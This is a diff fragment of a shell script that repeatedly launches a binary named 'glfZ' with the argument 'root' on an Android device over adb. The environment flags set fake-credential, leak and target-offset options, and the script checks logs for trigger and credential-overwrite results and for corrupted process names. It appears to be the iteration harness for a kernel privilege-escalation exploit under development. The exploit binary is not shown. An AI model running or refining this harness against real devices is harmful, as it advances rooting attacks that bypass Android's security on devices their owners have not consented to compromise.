@@ -12,7 +12,7 @@ for k in $(seq 1 $N); do
   timeout 10 adb -s $DEV shell 'killall -9 glfZ 2>/dev/null' >/dev/null 2>&1
   timeout 15 adb -s $DEV shell 'rm -f /data/local/tmp/gl12.log' >/dev/null 2>&1
   sleep 1
-  timeout 25 adb -s $DEV shell "cd /data/local/tmp && $E G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_TGT_REL=0x8b8 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1 G12_COMM_SELF_CHECK=1 nohup ./glfZ root >/dev/null 2>&1 &" >/dev/null 2>&1
+  timeout 25 adb -s $DEV shell "cd /data/local/tmp && $E G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_TGT_REL=0x8b8 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1 G12_COMM_SELF_CHECK=1 G12_WRITE_VAL=0 nohup ./glfZ root >/dev/null 2>&1 &" >/dev/null 2>&1
   for _w in $(seq 1 14); do sleep 1
     grep -qa trig-ret /dev/null 2>/dev/null
     R=$(timeout 6 adb -s $DEV shell 'grep -ac "trig-ret" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r')
@@ -21,7 +21,7 @@ for k in $(seq 1 $N); do
   sleep 2
   ST=$(timeout 10 adb -s $DEV shell 'grep -aE "trig-ret|fv-done" /data/local/tmp/gl12.log 2>/dev/null|tail -2|tr "\n" "|"' 2>/dev/null|tr -d '\r')
   TGT=$(timeout 10 adb -s $DEV shell 'grep -a fakecredlow /data/local/tmp/gl12.log 2>/dev/null|tail -1' 2>/dev/null|tr -d '\r')
-  CM=$(timeout 12 adb -s $DEV shell 'grep -a "selfcomm\|maincomm" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')
+  CM=$(timeout 12 adb -s $DEV shell 'grep -aE "selfcomm|maincomm" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')
   echo "      comm: $CM" >> $LOG
   BAD=$(timeout 20 adb -s $DEV shell 'for p in /proc/[0-9]*; do c=$(cat $p/comm 2>/dev/null); case "$c" in ""|*[![:print:]]*) [ -n "$c" ] && echo "${p#/proc/}:$(printf %s "$c"|od -An -tx1|head -1)";; esac; done' 2>/dev/null|tr -d '\r'|head -3)
   echo "  [$k] $ST" >> $LOG
